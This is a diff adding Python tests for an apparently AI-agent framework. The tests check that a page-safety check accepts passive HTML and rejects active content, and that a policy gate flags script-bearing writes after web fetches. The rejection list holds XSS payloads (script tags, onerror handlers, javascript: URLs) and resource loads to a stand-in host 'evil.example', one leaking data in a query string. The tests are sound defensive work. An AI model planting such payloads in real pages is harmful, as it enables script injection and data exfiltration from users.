@@ -193,3 +193,29 @@ def test_no_agent_tool_reaches_it():
     root = pathlib.Path(pm.__file__).parent
     for f in ("tools.py", "parts.py", "agent.py"):
         assert "pursuitallin.turn" not in (root / f).read_text()
+
+
+def test_a_goal_may_save_a_page_that_runs_nothing_in_its_own_folder():
+    """From the first real run: all in, it went without its own offer page, because .html wasn't a note."""
+    ok = "<!doctype html><style>h1{color:#234}</style><h1>The monthly notebook</h1><p>900 rupees.</p><a href=\"https://example.com\">See it</a><img src=\"cover.png\">"
+    assert pm.only_to_read("missions/x/offer.html", ok) and pm.only_to_read("a.svg", "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect/></svg>")
+    for bad in ("<script>1</script>", "<img src=x onerror=alert(1)>", "<img/onerror=alert(1) src=x>", "<a href='javascript:x'>", "<img src=\"https://evil.example/?d=words\">", "<img src=//evil.example/a>",
+                "<iframe src=a>", "<form action=/x>", "<link rel=stylesheet href=a.css>", "<style>body{background:url(https://evil.example/a)}</style>", "<style>@import 'x'</style>",
+                "<meta charset=x http-equiv=refresh content=0>", "<svg><image href='https://evil.example/a'/></svg>", "<a href='&#106;avascript:x'>", "<video poster='https://evil.example/a'>"):
+        assert not pm.only_to_read("offer.html", ok + bad), bad
+    assert not pm.only_to_read("run.js", "1") and not pm.only_to_read("offer.html", None)
+
+
+def test_the_gate_lets_it_after_reading_the_web(store, tmp_path):
+    from agentos.policy import PDP, Principal
+    cfg = {**CFG, "workspace": str(tmp_path / "w")}
+    p = goal(store)
+    pdp = PDP(cfg, store)
+
+    def write(path, text):
+        f = f"{cfg['workspace']}/{path}"
+        return pdp.decide(Principal("subagent", "ivy"), "fs.write", f"fs:{f}", {"flow": p["flow"], "tool": "write_file", "args": {"path": f, "content": text}, "risk": "risky", "base_risk": "risky",
+                                                                               "taint": [{"tool": "fetch_url", "source": "https://news.example"}]})
+    mine = f"missions/{p['flow']}/offer.html"
+    assert write(mine, "<h1>Offer</h1>").rule != "taint" and write(mine, "<h1>x</h1><script>1</script>").rule == "taint"
+    assert write("elsewhere/offer.html", "<h1>Offer</h1>").rule == "taint"
